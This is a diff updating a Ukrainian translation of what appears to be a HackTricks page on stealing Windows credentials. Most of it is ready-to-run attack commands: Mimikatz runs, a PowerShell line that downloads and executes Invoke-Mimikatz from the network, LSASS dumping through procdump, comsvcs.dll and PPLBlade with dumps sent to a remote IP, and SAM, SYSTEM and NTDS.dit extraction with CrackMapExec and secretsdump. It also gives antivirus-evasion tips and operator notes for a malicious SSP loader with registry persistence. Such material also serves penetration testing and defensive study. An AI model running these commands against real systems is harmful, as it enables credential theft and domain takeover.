@@ -1,8 +1,8 @@
-# Викрадення облікових даних Windows
+# <span class="translation-source-anchor" id="stealing-windows-credentials"></span>Викрадення облікових даних Windows
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Облікові дані Mimikatz
+## <span class="translation-source-anchor" id="credentials-mimikatz"></span>Облікові дані: Mimikatz
 
 ```bash
 #Elevate Privileges to extract the credentials
@@ -18,9 +18,9 @@ lsadump::sam
 mimikatz "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::lsa /inject" "lsadump::sam" "lsadump::cache" "sekurlsa::ekeys" "exit"
 ```
 
-**Знайдіть інші речі, які може робити Mimikatz, на** [**цій сторінці**](credentials-mimikatz.md)**.**
+**Дізнайтеся більше про можливості Mimikatz на** [**цій сторінці**](credentials-mimikatz.md).
 
-### Invoke-Mimikatz
+### <span class="translation-source-anchor" id="invoke-mimikatz"></span>Запуск Mimikatz
 
 ```bash
 IEX (New-Object System.Net.Webclient).DownloadString('https://raw.githubusercontent.com/clymb3r/PowerShell/master/Invoke-Mimikatz/Invoke-Mimikatz.ps1')
@@ -28,11 +28,11 @@ Invoke-Mimikatz -DumpCreds #Dump creds from memory
 Invoke-Mimikatz -Command '"privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::lsa /inject" "lsadump::sam" "lsadump::cache" "sekurlsa::ekeys" "exit"'
 ```
 
-[**Дізнайтеся про деякі можливі засоби захисту облікових даних тут.**](credentials-protections.md) **Ці засоби захисту можуть перешкодити Mimikatz викрасти деякі облікові дані.**
+[**Дізнайтеся тут про деякі можливі засоби захисту облікових даних.**](credentials-protections.md) **Ці засоби захисту можуть завадити Mimikatz отримати деякі облікові дані.**
 
-## Облікові дані в Meterpreter
+## <span class="translation-source-anchor" id="credentials-with-meterpreter"></span>Облікові дані за допомогою Meterpreter
 
-Використовуйте [**Credentials Plugin**](https://github.com/carlospolop/MSF-Credentials), **який** я створив, щоб **шукати паролі та хеші** на машині жертви.
+Скористайтеся [**модулем облікових даних**](https://github.com/carlospolop/MSF-Credentials) **, який** я створив, щоб **шукати паролі та хеші** на системі жертви.
 
 ```bash
 #Credentials from SAM
@@ -51,12 +51,12 @@ mimikatz_command -f "lsadump::lsa /inject"
 mimikatz_command -f "lsadump::sam"
 ```
 
-## Обхід AV
+## <span class="translation-source-anchor" id="bypassing-av"></span>Обхід антивірусу
 
 ### Procdump + Mimikatz
 
 Оскільки **Procdump від** [**SysInternals** ](https://docs.microsoft.com/en-us/sysinternals/downloads/sysinternals-suite)**є легітимним інструментом Microsoft**, Defender його не виявляє.\
-За допомогою цього інструмента можна **створити dump процесу lsass**, **завантажити dump** і **локально витягти** з нього **облікові дані**.
+За допомогою цього інструмента можна **створити дамп процесу lsass**, **завантажити дамп** і **витягти** з нього **облікові дані локально** .
 
 Також можна скористатися [SharpDump](https://github.com/GhostPack/SharpDump).
 
@@ -77,16 +77,16 @@ mimikatz # sekurlsa::minidump lsass.dmp
 mimikatz # sekurlsa::logonPasswords
 ```
 
-Цей процес виконується автоматично за допомогою [SprayKatz](https://github.com/aas-n/spraykatz): `./spraykatz.py -u H4x0r -p L0c4L4dm1n -t 192.168.1.0/24`
+Цей процес автоматизовано за допомогою [SprayKatz](https://github.com/aas-n/spraykatz): `./spraykatz.py -u H4x0r -p L0c4L4dm1n -t 192.168.1.0/24`
 
-**Примітка**: Деякі **AV** можуть **виявляти** використання **procdump.exe для створення дампа lsass.exe** як **шкідливе**, оскільки вони **виявляють** рядки **"procdump.exe" і "lsass.exe"**. Тому **непомітніше** передавати **PID** lsass.exe як **аргумент** procdump **замість** імені **lsass.exe.**
+**Примітка**: Деякі **антивіруси** можуть **виявляти** як **шкідливе** використання **procdump.exe для створення дампа lsass.exe**, це відбувається тому, що вони **виявляють** рядки **"procdump.exe" і "lsass.exe"**. Тому **менш помітно** передати **як** **аргумент** **PID** процесу lsass.exe для procdump **замість** **назви lsass.exe.**
 
-### Створення дампа lsass за допомогою **comsvcs.dll**
+### <span class="translation-source-anchor" id="dumping-lsass-with-comsvcsdll"></span>Створення дампа lsass за допомогою **comsvcs.dll**
 
-DLL із назвою **comsvcs.dll**, розташована в `C:\Windows\System32`, відповідає за **створення дампа пам’яті процесу** в разі збою. Ця DLL містить **функцію** **`MiniDumpW`**, призначену для виклику за допомогою `rundll32.exe`.\
-Перші два аргументи не мають значення, але третій складається з трьох компонентів. Першим компонентом є ID процесу, дамп якого потрібно створити, другим — шлях до файлу дампа, а третім має бути лише слово **full**. Альтернативних варіантів немає.\
-Після обробки цих трьох компонентів DLL створює файл дампа та записує в нього пам’ять указаного процесу.\
-**comsvcs.dll** можна використовувати для створення дампа процесу lsass, тож завантажувати й запускати procdump не потрібно. Цей метод докладно описано тут: [https://en.hackndo.com/remote-lsass-dump-passwords/](https://en.hackndo.com/remote-lsass-dump-passwords).<sup>[[9]](#references)</sup>
+DLL-бібліотека з назвою **comsvcs.dll** , розташована в `C:\Windows\System32`, відповідає за **створення дампа пам’яті процесу** у разі аварійного завершення. Ця DLL містить **функцію** під назвою **`MiniDumpW`**, яку можна викликати за допомогою `rundll32.exe`.\
+Перші два аргументи не мають значення, але третій поділено на три компоненти. Перший компонент — це ідентифікатор процесу, дамп якого потрібно створити; другий — шлях до файлу дампа, а третій має бути саме словом **full**. Інших варіантів немає.\
+Після розбору цих трьох компонентів DLL створює файл дампа й записує в нього пам’ять указаного процесу.\
+**comsvcs.dll** можна використовувати для створення дампа процесу lsass, тож завантажувати й запускати procdump не потрібно. Цей метод детально описано на [https://en.hackndo.com/remote-lsass-dump-passwords/](https://en.hackndo.com/remote-lsass-dump-passwords).<sup>[[9]](#references)</sup>
 
 Для виконання використовується така команда:
 
@@ -94,29 +94,29 @@ DLL із назвою **comsvcs.dll**, розташована в `C:\Windows\Sys
 rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 ```
 
-**Цей процес можна автоматизувати за допомогою** [**lssasy**](https://github.com/Hackndo/lsassy)**.**
+**Цей процес можна автоматизувати за допомогою** [**lssasy**](https://github.com/Hackndo/lsassy).
 
-### **Створення дампа lsass за допомогою Task Manager**
+### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**Створення дампа lsass за допомогою диспетчера завдань**
 
-1. Клацніть правою кнопкою миші на панелі завдань і виберіть Task Manager
-2. Натисніть More details
-3. На вкладці Processes знайдіть процес "Local Security Authority Process"
-4. Клацніть правою кнопкою миші на процесі "Local Security Authority Process" і виберіть "Create dump file".
+1. Клацніть правою кнопкою миші панель завдань і виберіть «Диспетчер завдань»
+2. Натисніть «Докладніше»
+3. На вкладці «Процеси» знайдіть процес «Local Security Authority Process»
+4. Клацніть правою кнопкою миші процес «Local Security Authority Process» і виберіть «Створити файл дампа».
 
-### Створення дампа lsass за допомогою procdump
+### <span class="translation-source-anchor" id="dumping-lsass-with-procdump"></span>Створення дампа lsass за допомогою procdump
 
-[Procdump](https://docs.microsoft.com/en-us/sysinternals/downloads/procdump) — це бінарний файл із цифровим підписом Microsoft, який входить до складу набору [sysinternals](https://docs.microsoft.com/en-us/sysinternals/).
+[Procdump](https://docs.microsoft.com/en-us/sysinternals/downloads/procdump) — це підписаний корпорацією Microsoft виконуваний файл, що входить до набору [sysinternals](https://docs.microsoft.com/en-us/sysinternals/).
 
-Раніше створений дамп аварійного завершення роботи всієї системи або його стиснута копія в доступній папці користувача можуть зберігати облікові дані для офлайн-аналізу. Назви файлів на кшталт `MEMORY.DMP` і `MEMORY.7z` — лише підказки для перевірки: перевірте походження файлу та доступ до нього й не припускайте, що він містить придатні до використання або актуальні облікові дані.
+Уже наявний повний дамп аварійного завершення системи або його стиснута копія в доступній папці користувача можуть містити облікові дані для офлайн-аналізу. Назви файлів, як-от `MEMORY.DMP` і `MEMORY.7z`, є лише приводом для перевірки: встановіть походження файлів і перевірте доступ до них, не припускаючи, що вони містять придатні або актуальні облікові дані.
 
 ```
 Get-Process -Name LSASS
 .\procdump.exe -ma 608 lsass.dmp
 ```
 
-## Офлайн-вилучення облікових даних зі знімків VM
+## <span class="translation-source-anchor" id="offline-credential-extraction-from-vm-snapshots"></span>Офлайн-вилучення облікових даних зі знімків віртуальних машин
 
-Читабельна резервна копія VM може містити збережений **образ пам’яті гостьової системи**, навіть якщо немає доступу до запущеної гостьової системи чи LSASS. Для VMware знайдіть метадані знімка `.vmsn` і пов’язаний із ними файл `.vmem`, якщо він є; не плутайте жоден із них із образом диска `.vmdk`. `VMkatz` аналізує знімки або дані каталогів VM і може відновити [облікові дані сеансів входу Windows](credentials-mimikatz.md), як-от хеші й квитки, з пам’яті гостьової системи. Він також може перевіряти віртуальні диски на наявність даних SAM/LSA. Необхідна умова — доступ до файлів резервної копії, а не права налагодження на запущеній VM.<sup>[[17]](#references)[[18]](#references)</sup>
+Файл резервної копії віртуальної машини, який можна прочитати, може містити збережений **образ пам’яті гостьової системи**, навіть якщо немає доступу до запущеної гостьової системи чи LSASS. У VMware знайдіть метадані знімка `.vmsn` та пов’язаний із ним файл `.vmem`, якщо він є; не плутайте жоден із них із образом диска `.vmdk`. `VMkatz` аналізує знімки або вхідні дані каталогів віртуальних машин і може відновлювати з пам’яті гостьової системи [облікові дані сеансів входу Windows](credentials-mimikatz.md), як-от хеші й квитки. Він також може перевіряти віртуальні диски на наявність матеріалів SAM/LSA. Обов’язковою умовою є доступ до файлів резервної копії, а не права налагодження запущеної віртуальної машини.<sup>[[17]](#references)[[18]](#references)</sup>
 
 ```bash
 vmkatz snapshot.vmsn
@@ -124,76 +124,76 @@ vmkatz --disk disk.vmdk snapshot.vmsn   # Resolve paged-out data when a disk is 
 vmkatz /path/to/vm-directory/          # Discover supported VM files
 ```
 
-Приклад у Checkpoint відновив **локальний** NT-хеш Administrator зі знімка standalone VM. Він пройшов автентифікацію в домені лише після окремого підтвердження повторного використання пароля; локальний хеш із резервної копії сам по собі не є обліковими даними домену. На хості з обмеженим обсягом пам’яті VMkatz може сканувати й вивільняти сторінки поступово, але все одно може бути доцільніше скопіювати знімок на більший хост для аналізу.<sup>[[17]](#references)[[18]](#references)</sup>
+У прикладі з розділу «Контрольна точка» знімок автономної віртуальної машини дав змогу відновити NT-хеш **локального** облікового запису адміністратора. Автентифікація в домені вдалася лише після окремого підтвердження повторного використання пароля; локальний хеш із резервної копії сам по собі не є доменними обліковими даними. На хості з обмеженим обсягом пам’яті VMkatz може сканувати й вивільняти сторінки поступово, але все ж може бути доцільніше скопіювати знімок на потужніший хост для аналізу.<sup>[[17]](#references)[[18]](#references)</sup>
 
-## Дампінг lsass за допомогою PPLBlade
+## <span class="translation-source-anchor" id="dumpin-lsass-with-pplblade"></span>Створення дампа lsass за допомогою PPLBlade
 
-[**PPLBlade**](https://github.com/tastypepperoni/PPLBlade) — це інструмент для дампінгу захищених процесів, який підтримує обфускацію дампу пам’яті та його передавання на віддалені робочі станції без запису на диск.
+[**PPLBlade**](https://github.com/tastypepperoni/PPLBlade) — це інструмент для створення дампів захищених процесів, який підтримує обфускацію дампа пам’яті та його передавання на віддалені робочі станції без збереження на диску.
 
 **Основні функції**:
 
 1. Обхід захисту PPL
-2. Обфускація файлів дампу пам’яті для обходу механізмів виявлення Defender на основі сигнатур
-3. Завантаження дампу пам’яті методами RAW і SMB без запису на диск (безфайловий дамп)
+2. Обфускація файлів дампа пам’яті для обходу механізмів виявлення Defender на основі сигнатур
+3. Вивантаження дампа пам’яті за допомогою методів RAW і SMB без запису на диск (безфайловий дамп)
 
 ```bash
 PPLBlade.exe --mode dump --name lsass.exe --handle procexp --obfuscate --dumpmode network --network raw --ip 192.168.1.17 --port 1234
 ```
 
-## LalsDumper – dumping LSASS на основі SSP без MiniDumpWriteDump
+## <span class="translation-source-anchor" id="lalsdumper--ssp-based-lsass-dumping-without-minidumpwritedump"></span>LalsDumper — дамп LSASS на основі SSP без MiniDumpWriteDump
 
-Ink Dragon використовує триетапний дампер під назвою **LalsDumper**, який ніколи не викликає `MiniDumpWriteDump`, тож EDR-хуки для цього API не спрацьовують:<sup>[[3]](#references)</sup>
+Ink Dragon використовує триетапний дампер під назвою **LalsDumper** , який ніколи не викликає `MiniDumpWriteDump`, тому перехоплювачі EDR для цього API не спрацьовують:<sup>[[3]](#references)</sup>
 
-1. **Завантажувач Stage 1 (`lals.exe`)** – шукає у `fdp.dll` заповнювач із 32 малих літер `d`, замінює його абсолютним шляхом до `rtu.txt`, зберігає пропатчену DLL як `nfdp.dll` і викликає `AddSecurityPackageA("nfdp","fdp")`. Це змушує **LSASS** завантажити шкідливу DLL як нового Security Support Provider (SSP).
-2. **Stage 2 усередині LSASS** – коли LSASS завантажує `nfdp.dll`, DLL читає `rtu.txt`, застосовує XOR до кожного байта зі значенням `0x20` і відображає декодований blob у пам’ять, перш ніж передати йому виконання.
-3. **Stage 3 — дампер** – завантажене в пам’ять payload повторно реалізує логіку MiniDump за допомогою **прямих системних викликів**, визначених за хешованими назвами API (`seed = 0xCD7815D6; h ^= (ch + ror32(h,8))`). Спеціально призначений експорт `Tom` відкриває `%TEMP%\<pid>.ddt`, записує стиснений дамп LSASS у файл і закриває дескриптор, щоб пізніше можна було виконати ексфільтрацію.
+1. **Завантажувач етапу 1 (`lals.exe`)** — шукає в `fdp.dll` заповнювач із 32 малих літер `d`, замінює його абсолютним шляхом до `rtu.txt`, зберігає виправлену DLL як `nfdp.dll` і викликає `AddSecurityPackageA("nfdp","fdp")`. Це змушує **LSASS** завантажити шкідливу DLL як нового постачальника підтримки безпеки (SSP).
+2. **Етап 2 у LSASS** — коли LSASS завантажує `nfdp.dll`, DLL читає `rtu.txt`, застосовує XOR до кожного байта з `0x20` і відображає декодований блок у пам’ять, перш ніж передати виконання.
+3. **Дампер етапу 3** — відображене корисне навантаження повторно реалізує логіку MiniDump за допомогою **прямих системних викликів** , визначених за хешованими назвами API (`seed = 0xCD7815D6; h ^= (ch + ror32(h,8))`). Спеціальний експорт із назвою `Tom` відкриває `%TEMP%\<pid>.ddt`, записує стиснений дамп LSASS у файл і закриває дескриптор, щоб ексфільтрацію можна було виконати пізніше.
 
-Примітки для оператора:
+Примітки оператора:
 
-* Зберігайте `lals.exe`, `fdp.dll`, `nfdp.dll` і `rtu.txt` в одній директорії. Stage 1 замінює жорстко заданий заповнювач абсолютним шляхом до `rtu.txt`, тож розміщення файлів у різних директоріях порушить ланцюжок.
-* Реєстрація відбувається шляхом додавання `nfdp` до `HKLM\SYSTEM\CurrentControlSet\Control\Lsa\Security Packages`. Щоб LSASS повторно завантажував SSP під час кожного запуску, це значення можна додати заздалегідь.
-* Файли `%TEMP%\*.ddt` містять стиснені дампи. Розпакуйте їх локально, а потім передайте Mimikatz/Volatility для отримання облікових даних.
-* Для успішного виклику `AddSecurityPackageA` під час запуску `lals.exe` потрібні права адміністратора/SeTcb. Після повернення виклику LSASS непомітно завантажує шахрайський SSP і виконує Stage 2.
-* Видалення DLL із диска не вивантажує її з LSASS. Видаліть запис реєстру та перезапустіть LSASS (перезавантажте систему) або залиште його для довготривалого закріплення.
+* Зберігайте `lals.exe`, `fdp.dll`, `nfdp.dll` і `rtu.txt` в одному каталозі. На етапі 1 жорстко заданий заповнювач замінюється абсолютним шляхом до `rtu.txt`, тому якщо розмістити файли окремо, ланцюжок не спрацює.
+* Реєстрація виконується додаванням `nfdp` до `HKLM\SYSTEM\CurrentControlSet\Control\Lsa\Security Packages`. Ви можете самостійно додати це значення, щоб LSASS перезавантажував SSP під час кожного запуску.
+* Файли `%TEMP%\*.ddt` — це стиснені дампи. Розпакуйте їх локально, а потім передайте Mimikatz/Volatility для вилучення облікових даних.
+* Для запуску `lals.exe` потрібні права адміністратора/SeTcb, щоб `AddSecurityPackageA` виконався успішно; щойно виклик повертає результат, LSASS непомітно завантажує шахрайський SSP і виконує етап 2.
+* Видалення DLL із диска не вивантажує її з LSASS. Видаліть запис реєстру й перезапустіть LSASS (перезавантажте систему) або залиште його для тривалого закріплення.
 
 ## CrackMapExec
 
-### Dump SAM hashes
+### <span class="translation-source-anchor" id="dump-sam-hashes"></span>Вивантажити хеші SAM
 
 ```
 cme smb 192.168.1.0/24 -u UserNAme -p 'PASSWORDHERE' --sam
 ```
 
-### Dump секретів LSA
+### <span class="translation-source-anchor" id="dump-lsa-secrets"></span>Вивантажити секрети LSA
 
 ```
 cme smb 192.168.1.0/24 -u UserNAme -p 'PASSWORDHERE' --lsa
 ```
 
-### Створення дампу NTDS.dit із цільового DC
+### <span class="translation-source-anchor" id="dump-the-ntdsdit-from-target-dc"></span>Вивантажити NTDS.dit із цільового контролера домену
 
 ```
 cme smb 192.168.1.100 -u UserNAme -p 'PASSWORDHERE' --ntds
 #~ cme smb 192.168.1.100 -u UserNAme -p 'PASSWORDHERE' --ntds vss
 ```
 
-### Створити дамп історії паролів NTDS.dit із цільового DC
+### <span class="translation-source-anchor" id="dump-the-ntdsdit-password-history-from-target-dc"></span>Вивантажити історію паролів NTDS.dit із цільового контролера домену
 
 ```
 #~ cme smb 192.168.1.0/24 -u UserNAme -p 'PASSWORDHERE' --ntds-history
 ```
 
-### Показати атрибут pwdLastSet для кожного облікового запису NTDS.dit
+### <span class="translation-source-anchor" id="show-the-pwdlastset-attribute-for-each-ntdsdit-account"></span>Показати атрибут pwdLastSet для кожного облікового запису NTDS.dit
 
 ```
 #~ cme smb 192.168.1.0/24 -u UserNAme -p 'PASSWORDHERE' --ntds-pwdLastSet
 ```
 
-## Викрадення SAM & SYSTEM
+## <span class="translation-source-anchor" id="stealing-sam--system"></span>Викрадення SAM і SYSTEM
 
-Ці файли мають бути **розташовані** в _C:\windows\system32\config\SAM_ і _C:\windows\system32\config\SYSTEM._ Але **їх не можна просто скопіювати звичайним способом**, оскільки вони захищені.
+Ці файли мають бути **розташовані** в _C:\windows\system32\config\SAM_ і _C:\windows\system32\config\SYSTEM._ Але **їх не можна просто скопіювати звичайним способом** , оскільки вони захищені.
 
-### З реєстру
+### <span class="translation-source-anchor" id="from-registry"></span>З реєстру
 
 Найпростіший спосіб викрасти ці файли — отримати їхню копію з реєстру:
 
@@ -203,22 +203,22 @@ reg save HKLM\system system
 reg save HKLM\security security
 ```
 
-**Завантажте** ці файли на свою машину Kali та **витягніть хеші** за допомогою:
+**Завантажте** ці файли на свій комп’ютер із Kali та **отримайте хеші** за допомогою:
 
 ```
 samdump2 SYSTEM SAM
 impacket-secretsdump -sam sam -security security -system system LOCAL
 ```
 
-### Volume Shadow Copy
+### <span class="translation-source-anchor" id="volume-shadow-copy"></span>Тіньова копія тому
 
-За допомогою цієї служби можна копіювати захищені файли. Для цього потрібні права Administrator.
+За допомогою цієї служби можна копіювати захищені файли. Для цього потрібні права адміністратора.
 
-Про інший спосіб роботи з уже відкритими знімками на доступній мережевій спільній папці див. [SMB Previous Versions](../../network-services-pentesting/pentesting-smb/#read-previous-versions-exposed-by-a-share).
+Інший спосіб роботи з уже відкритими знімками на доступному для читання мережевому ресурсі описано в розділі [Попередні версії SMB](../../network-services-pentesting/pentesting-smb/#read-previous-versions-exposed-by-a-share).
 
-#### Using vssadmin
+#### <span class="translation-source-anchor" id="using-vssadmin"></span>Використання vssadmin
 
-Бінарний файл vssadmin доступний лише у версіях Windows Server.
+Двійковий файл vssadmin доступний лише у версіях Windows Server.
 
 ```bash
 vssadmin create shadow /for=C:
@@ -233,7 +233,7 @@ copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy8\windows\ntds\ntds.dit C:\Ex
 mklink /d c:\shadowcopy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\
 ```
 
-Але те саме можна зробити з **Powershell**. Ось приклад **копіювання файлу SAM** (використовується диск «C:», а файл зберігається в C:\users\Public), але цей спосіб можна використати для копіювання будь-якого захищеного файлу:
+Але те саме можна зробити за допомогою **Powershell**. Ось приклад **копіювання файлу SAM** (використовується жорсткий диск «C:», а файл зберігається в C:\users\Public), але цей спосіб можна використовувати для копіювання будь-якого захищеного файлу:
 
 ```bash
 $service=(Get-Service -name VSS)
@@ -250,27 +250,27 @@ $volume.Delete();if($notrunning -eq 1){$service.Stop()}
 
 ### Invoke-NinjaCopy
 
-Нарешті, ви також можете скористатися [**PS script Invoke-NinjaCopy**](https://github.com/PowerShellMafia/PowerSploit/blob/master/Exfiltration/Invoke-NinjaCopy.ps1), щоб створити копії SAM, SYSTEM і ntds.dit.
+Нарешті, можна скористатися [**скриптом PS Invoke-NinjaCopy**](https://github.com/PowerShellMafia/PowerSploit/blob/master/Exfiltration/Invoke-NinjaCopy.ps1), щоб скопіювати SAM, SYSTEM і ntds.dit.
 
 ```bash
 Invoke-NinjaCopy.ps1 -Path "C:\Windows\System32\config\sam" -LocalDestination "c:\copy_of_local_sam"
 ```
 
-## **Облікові дані Active Directory — NTDS.dit**
+## <span class="translation-source-anchor" id="active-directory-credentials---ntdsdit"></span>**Облікові дані Active Directory — NTDS.dit**
 
-Файл **NTDS.dit** відомий як серце **Active Directory** і містить важливі дані про об’єкти користувачів, групи та їхнє членство. Саме в ньому зберігаються **хеші паролів** користувачів домену. Цей файл є базою даних **Extensible Storage Engine (ESE)** і розташований за шляхом **_%SystemRoom%/NTDS/ntds.dit_**.
+Файл **NTDS.dit** вважається серцем **Active Directory**: у ньому зберігаються важливі дані про об’єкти користувачів і груп, а також їхнє членство в групах. Саме тут зберігаються **хеші паролів** користувачів домену. Цей файл є базою даних **Extensible Storage Engine (ESE)** і розташований за шляхом **_%SystemRoom%/NTDS/ntds.dit_**.
 
-У цій базі даних підтримуються три основні таблиці:
+У цій базі даних є три основні таблиці:
 
-- **Таблиця даних**: зберігає відомості про такі об’єкти, як користувачі та групи.
-- **Таблиця зв’язків**: відстежує зв’язки, наприклад членство в групах.
-- **Таблиця SD**: тут зберігаються **дескриптори безпеки** кожного об’єкта, що забезпечують безпеку та контроль доступу до збережених об’єктів.
+- **Таблиця даних**: у ній зберігаються відомості про такі об’єкти, як користувачі та групи.
+- **Таблиця зв’язків**: у ній відстежуються зв’язки, наприклад членство в групах.
+- **Таблиця SD**: у ній зберігаються **дескриптори безпеки** кожного об’єкта, що забезпечують безпеку та контроль доступу до збережених об’єктів.
 
-Дослідження Christoffer Andersson на рівні бази даних докладніше описує ці таблиці та їхню поведінку залежно від версії.<sup>[[8]](#references)</sup>
+У дослідженні Крістоффера Андерссона на рівні бази даних докладніше описано ці таблиці та особливості їхньої поведінки в різних версіях.<sup>[[8]](#references)</sup>
 
-Windows використовує _Ntdsa.dll_ для взаємодії з цим файлом, а його використовує _lsass.exe_. Тому **частина** файлу **NTDS.dit** може міститися **в пам’яті `lsass`** (імовірно, там зберігаються дані, до яких нещодавно зверталися, для підвищення продуктивності завдяки використанню **кешу**).
+Windows використовує _Ntdsa.dll_ для взаємодії з цим файлом, а він використовується процесом _lsass.exe_. Тоді **частина** файлу **NTDS.dit** може міститися **у пам’яті `lsass`** (імовірно, там можна знайти дані, до яких зверталися нещодавно, завдяки підвищенню продуктивності за допомогою **кешу**).
 
-#### Розшифрування хешів усередині NTDS.dit
+#### <span class="translation-source-anchor" id="decrypting-the-hashes-inside-ntdsdit"></span>Розшифрування хешів у NTDS.dit
 
 Хеш шифрується тричі:
 
@@ -278,11 +278,11 @@ Windows використовує _Ntdsa.dll_ для взаємодії з цим
 2. Розшифруйте **хеш** за допомогою **PEK** і **RC4**.
 3. Розшифруйте **хеш** за допомогою **DES**.
 
-**PEK** має **однакове значення на кожному контролері домену**, але він **зашифрований** у файлі **NTDS.dit** за допомогою специфічного для контролера домену **BOOTKEY** із його куща **SYSTEM**. Отже, для отримання облікових даних потрібні і **NTDS.dit**, і **SYSTEM** (`C:\Windows\System32\config\SYSTEM`).
+Значення **PEK** є **однаковим на кожному контролері домену**, але воно **зашифроване** у файлі **NTDS.dit** за допомогою специфічного для контролера домену **BOOTKEY** із вулика **SYSTEM** цього контролера домену. Отже, для отримання облікових даних потрібні і **NTDS.dit** , і **SYSTEM** (`C:\Windows\System32\config\SYSTEM`).
 
-Окрема [техніка перенаправлення таблиці дескрипторів ядра](../../binary-exploitation/windows-kernel-exploitation/file-handle-table-object-redirection.md) дає змогу скопіювати вже відкритий файловий об’єкт NTDS без VSS, але для цього потрібен примітив довільного читання/запису в ядрі контролера домену.<sup>[[16]](#references)</sup>
+Окрема [техніка перенаправлення таблиці дескрипторів ядра](../../binary-exploitation/windows-kernel-exploitation/file-handle-table-object-redirection.md) дає змогу скопіювати вже відкритий файловий об’єкт NTDS без VSS, але для цього потрібна примітива довільного читання/запису в ядрі контролера домену.<sup>[[16]](#references)</sup>
 
-### Копіювання NTDS.dit за допомогою Ntdsutil
+### <span class="translation-source-anchor" id="copying-ntdsdit-using-ntdsutil"></span>Копіювання NTDS.dit за допомогою Ntdsutil
 
 Доступно починаючи з Windows Server 2008.
 
@@ -290,49 +290,49 @@ Windows використовує _Ntdsa.dll_ для взаємодії з цим
 ntdsutil "ac i ntds" "ifm" "create full c:\copy-ntds" quit quit
 ```
 
-Ви також можете скористатися прийомом [**volume shadow copy**](#stealing-sam-and-system), щоб скопіювати файл **ntds.dit**. Пам’ятайте, що вам також знадобиться копія **файлу SYSTEM** (знову ж таки, скористайтеся прийомом [**отримання його з реєстру або використання volume shadow copy**](#stealing-sam-and-system)).
+Також можна скористатися прийомом із [**тіньовою копією тому**](#stealing-sam-and-system), щоб скопіювати файл **ntds.dit** . Пам’ятайте, що вам також знадобиться копія файлу **SYSTEM** (знову ж таки, [**вивантажте його з реєстру або скористайтеся прийомом із тіньовою копією тому**](#stealing-sam-and-system)).
 
-### **Вилучення хешів із NTDS.dit**
+### <span class="translation-source-anchor" id="extracting-hashes-from-ntdsdit"></span>**Видобування хешів із NTDS.dit**
 
-Отримавши файли **NTDS.dit** і **SYSTEM**, ви можете скористатися такими інструментами, як _secretsdump.py_, щоб **вилучити хеші**:
+Коли ви **отримали** файли **NTDS.dit** і **SYSTEM** , можна скористатися такими інструментами, як _secretsdump.py_ , щоб **видобути хеші**:
 
 ```bash
 secretsdump.py LOCAL -ntds ntds.dit -system SYSTEM -outputfile credentials.txt
 ```
 
-Ви також можете **автоматично витягти їх** за допомогою дійсного облікового запису адміністратора домену:
+Також їх можна **видобути автоматично** , використовуючи дійсний обліковий запис адміністратора домену:
 
 ```
 secretsdump.py -just-dc-ntlm <DOMAIN>/<USER>@<DOMAIN_CONTROLLER>
 ```
 
-Для **великих файлів NTDS.dit** рекомендується використовувати [gosecretsdump](https://github.com/c-sto/gosecretsdump).
+Для **великих файлів NTDS.dit** рекомендується використовувати для видобування [gosecretsdump](https://github.com/c-sto/gosecretsdump).
 
-Також можна використовувати **модуль metasploit**: _post/windows/gather/credentials/domain_hashdump_ або **mimikatz** `lsadump::lsa /inject`
+Нарешті, можна також скористатися **модулем Metasploit**: _post/windows/gather/credentials/domain_hashdump_ або **mimikatz** `lsadump::lsa /inject`
 
-### **Вилучення об’єктів домену з NTDS.dit до бази даних SQLite**
+### <span class="translation-source-anchor" id="extracting-domain-objects-from-ntdsdit-to-an-sqlite-database"></span>**Видобування об’єктів домену з NTDS.dit до бази даних SQLite**
 
-Об’єкти NTDS можна вилучити до бази даних SQLite за допомогою [ntdsdotsqlite](https://github.com/almandin/ntdsdotsqlite). Вилучаються не лише секрети, а й усі об’єкти та їхні атрибути, що дає змогу отримати додаткову інформацію, якщо вихідний файл NTDS.dit уже отримано.
+Об’єкти NTDS можна видобути до бази даних SQLite за допомогою [ntdsdotsqlite](https://github.com/almandin/ntdsdotsqlite). Видобуваються не лише секрети, а й усі об’єкти з їхніми атрибутами, що дає змогу додатково отримувати інформацію, якщо необроблений файл NTDS.dit уже отримано.
 
 ```
 ntdsdotsqlite ntds.dit -o ntds.sqlite --system SYSTEM.hive
 ```
 
-The `SYSTEM` hive є необов’язковим, але дає змогу розшифрувати secrets (NT- і LM-хеші, supplemental credentials, як-от cleartext passwords, ключі kerberos або trust, історію паролів NT і LM). Серед іншої інформації витягуються такі дані: облікові записи користувачів і машин із їхніми хешами, прапорці UAC, час останнього входу та зміни пароля, описи облікових записів, імена, UPN, SPN, групи й рекурсивне членство в них, дерево organizational units і членство в них, довірені домени з типом, напрямком та атрибутами trust...
+Вулик `SYSTEM` необов’язковий, але дає змогу розшифрувати секрети (хеші NT і LM, додаткові облікові дані, як-от паролі у відкритому тексті, ключі Kerberos або довірчих відносин, історію паролів NT і LM). Окрім іншої інформації, видобуваються такі дані: облікові записи користувачів і комп’ютерів із їхніми хешами, прапорці UAC, час останнього входу та зміни пароля, описи облікових записів, імена, UPN, SPN, групи та рекурсивне членство в них, дерево організаційних підрозділів і членство в них, довірені домени із зазначенням типу, напряму й атрибутів довірчих відносин…
 
 ## Lazagne
 
-Завантажте бінарний файл [тут](https://github.com/AlessandroZ/LaZagne/releases). Цей бінарний файл можна використовувати для отримання облікових даних із різного програмного забезпечення.
+Завантажте двійковий файл [тут](https://github.com/AlessandroZ/LaZagne/releases). Цей файл можна використовувати для видобування облікових даних із різних програм.
 
 ```
 lazagne.exe all
 ```
 
-## Інші інструменти для вилучення облікових даних із SAM і LSASS
+## <span class="translation-source-anchor" id="other-tools-for-extracting-credentials-from-sam-and-lsass"></span>Інші інструменти для видобування облікових даних із SAM і LSASS
 
-### Windows credentials Editor (WCE)
+### <span class="translation-source-anchor" id="windows-credentials-editor-wce"></span>Редактор облікових даних Windows (WCE)
 
-Цей інструмент можна використовувати для вилучення облікових даних із пам’яті. Завантажте його звідси: [http://www.ampliasecurity.com/research/windows-credentials-editor/](http://www.ampliasecurity.com/research/windows-credentials-editor/)
